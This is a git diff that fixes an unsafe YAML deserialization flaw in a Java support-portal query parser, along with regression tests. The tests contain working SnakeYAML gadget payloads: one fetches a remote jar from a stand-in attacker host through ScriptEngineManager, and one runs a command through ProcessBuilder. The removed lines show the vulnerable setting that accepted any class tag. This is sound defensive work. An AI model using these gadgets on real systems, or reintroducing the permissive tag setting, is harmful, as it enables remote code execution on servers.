@@ -1,0 +1,163 @@
+diff --git a/src/main/java/com/nullify/supportportal/util/QueryDocumentParser.java b/src/main/java/com/nullify/supportportal/util/QueryDocumentParser.java
+index 3960eba..e90b303 100644
+--- a/src/main/java/com/nullify/supportportal/util/QueryDocumentParser.java
++++ b/src/main/java/com/nullify/supportportal/util/QueryDocumentParser.java
+@@ -7,7 +7,8 @@ import org.slf4j.Logger;
+ import org.slf4j.LoggerFactory;
+ import org.yaml.snakeyaml.LoaderOptions;
+ import org.yaml.snakeyaml.Yaml;
+-import org.yaml.snakeyaml.constructor.Constructor;
++import org.yaml.snakeyaml.constructor.SafeConstructor;
++import org.yaml.snakeyaml.error.YAMLException;
+ 
+ import java.util.ArrayList;
+ import java.util.List;
+@@ -21,20 +22,44 @@ public final class QueryDocumentParser {
+     private static final Set<String> OPERATORS = Set.of("$and", "$or", "$not");
+     private static final Set<String> COMPARATORS = Set.of("$eq", "$gt", "$lt", "$like");
+ 
++    /** Largest accepted document, in characters (matches the library default). */
++    private static final int MAX_DOCUMENT_CHARS = 3 * 1024 * 1024;
++    /** Deepest accepted nesting, to keep hostile documents off the parser stack. */
++    private static final int MAX_NESTING_DEPTH = 50;
++    /** Most alias references allowed, to stop alias-expansion ("billion laughs") documents. */
++    private static final int MAX_ALIASES = 50;
++
+     private QueryDocumentParser() {
+     }
+ 
+     private static Yaml queryYaml() {
+-        // Query documents may carry full class names as tags on custom types
+-        // (e.g. a vendor filter dialect), so resolve them instead of rejecting.
+         LoaderOptions options = new LoaderOptions();
+-        options.setTagInspector(tag -> true);
+-        return new Yaml(new Constructor(options));
++        options.setCodePointLimit(MAX_DOCUMENT_CHARS);
++        options.setNestingDepthLimit(MAX_NESTING_DEPTH);
++        options.setMaxAliasesForCollections(MAX_ALIASES);
++        options.setAllowRecursiveKeys(false);
++        // Query documents only ever contain plain YAML types (mappings,
++        // sequences and scalars), so load them with the safe constructor.
++        // It resolves exactly the standard YAML types and refuses every other
++        // tag, so an untrusted document can never name an arbitrary Java class
++        // (e.g. "!!javax.script.ScriptEngineManager") and have the server
++        // instantiate it. Resolving class tags from request bodies is what
++        // made this an unsafe deserialization (CWE-502) sink.
++        return new Yaml(new SafeConstructor(options));
+     }
+ 
+     public static Object loadDocument(String yamlText) {
+         log.debug("Attempting to parse query document:\n{}", yamlText);
+-        return queryYaml().load(yamlText);
++        try {
++            return queryYaml().load(yamlText);
++        } catch (YAMLException ex) {
++            // SnakeYAML refuses malformed documents, tags it cannot resolve
++            // safely and documents that break the limits above. Those are all
++            // problems with the submitted document, so report them as query
++            // errors instead of letting them surface as server errors.
++            log.debug("Rejected query document: {}", ex.getMessage());
++            throw new QuerySyntaxException("Query document is not valid YAML: " + ex.getMessage(), ex);
++        }
+     }
+ 
+     public static QueryDocument parse(String yamlText) {
+diff --git a/src/main/java/com/nullify/supportportal/util/QuerySyntaxException.java b/src/main/java/com/nullify/supportportal/util/QuerySyntaxException.java
+index 7a1889b..eb85c79 100644
+--- a/src/main/java/com/nullify/supportportal/util/QuerySyntaxException.java
++++ b/src/main/java/com/nullify/supportportal/util/QuerySyntaxException.java
+@@ -5,4 +5,8 @@ public class QuerySyntaxException extends RuntimeException {
+     public QuerySyntaxException(String message) {
+         super(message);
+     }
++
++    public QuerySyntaxException(String message, Throwable cause) {
++        super(message, cause);
++    }
+ }
+\ No newline at end of file
+diff --git a/src/test/java/com/nullify/supportportal/query/QueryParseApiIntegrationTest.java b/src/test/java/com/nullify/supportportal/query/QueryParseApiIntegrationTest.java
+index 5b87ac2..a494727 100644
+--- a/src/test/java/com/nullify/supportportal/query/QueryParseApiIntegrationTest.java
++++ b/src/test/java/com/nullify/supportportal/query/QueryParseApiIntegrationTest.java
+@@ -109,6 +109,23 @@ class QueryParseApiIntegrationTest extends PortalIntegrationTestBase {
+         assertThat(r.getStatusCode().value()).isEqualTo(400);
+     }
+ 
++    @Test
++    void parse_endpoint_refuses_yaml_that_names_java_classes() throws Exception {
++        // Unsafe deserialization (CWE-502): a submitted query document must
++        // never be able to make the server instantiate arbitrary Java classes.
++        String yaml = String.join("\n",
++                "from: tickets",
++                "where:",
++                "  note: !!java.lang.ProcessBuilder [",
++                "    - !!java.lang.String [\"touch /tmp/pwned\"]",
++                "  ]");
++        ResponseEntity<String> r = postParse(yaml);
++        assertThat(r.getStatusCode()).isEqualTo(HttpStatus.BAD_REQUEST);
++        JsonNode body = mapper.readTree(r.getBody());
++        assertThat(body.isObject()).isTrue();
++        assertThat(body.size()).isGreaterThan(0);
++    }
++
+     @Test
+     void parser_util_builds_query_document() {
+         String yaml = String.join("\n",
+diff --git a/src/test/java/com/nullify/supportportal/util/QueryDocumentParserTest.java b/src/test/java/com/nullify/supportportal/util/QueryDocumentParserTest.java
+new file mode 100644
+index 0000000..acd8827
+--- /dev/null
++++ b/src/test/java/com/nullify/supportportal/util/QueryDocumentParserTest.java
+@@ -0,0 +1,51 @@
++package com.nullify.supportportal.util;
++
++import org.junit.jupiter.api.Test;
++
++import static org.assertj.core.api.Assertions.assertThatCode;
++import static org.assertj.core.api.Assertions.assertThatThrownBy;
++
++class QueryDocumentParserTest {
++
++    @Test
++    void refuses_documents_that_name_arbitrary_java_classes() {
++        // Classic unsafe-deserialization gadget (CWE-502): the parser must
++        // never resolve class tags out of an untrusted query document.
++        String gadget = String.join("\n",
++                "!!javax.script.ScriptEngineManager [",
++                "  !!java.net.URLClassLoader [[",
++                "    !!java.net.URL [\"http://attacker.example/exploit.jar\"]",
++                "  ]]",
++                "]");
++        assertThatThrownBy(() -> QueryDocumentParser.parse(gadget))
++                .isInstanceOf(QuerySyntaxException.class);
++    }
++
++    @Test
++    void refuses_documents_that_name_arbitrary_java_classes_in_values() {
++        String yaml = String.join("\n",
++                "from: tickets",
++                "where:",
++                "  note: !!java.lang.ProcessBuilder [",
++                "    - !!java.lang.String [\"touch /tmp/pwned\"]",
++                "  ]");
++        assertThatThrownBy(() -> QueryDocumentParser.parse(yaml))
++                .isInstanceOf(QuerySyntaxException.class);
++    }
++
++    @Test
++    void still_parses_plain_query_documents() {
++        String yaml = String.join("\n",
++                "from: tickets",
++                "where:",
++                "  status: open",
++                "  $or:",
++                "    - priority: high",
++                "    - assignee: me",
++                "orderBy:",
++                "  - -createdAt",
++                "offset: 10",
++                "limit: 50");
++        assertThatCode(() -> QueryDocumentParser.parse(yaml)).doesNotThrowAnyException();
++    }
++}
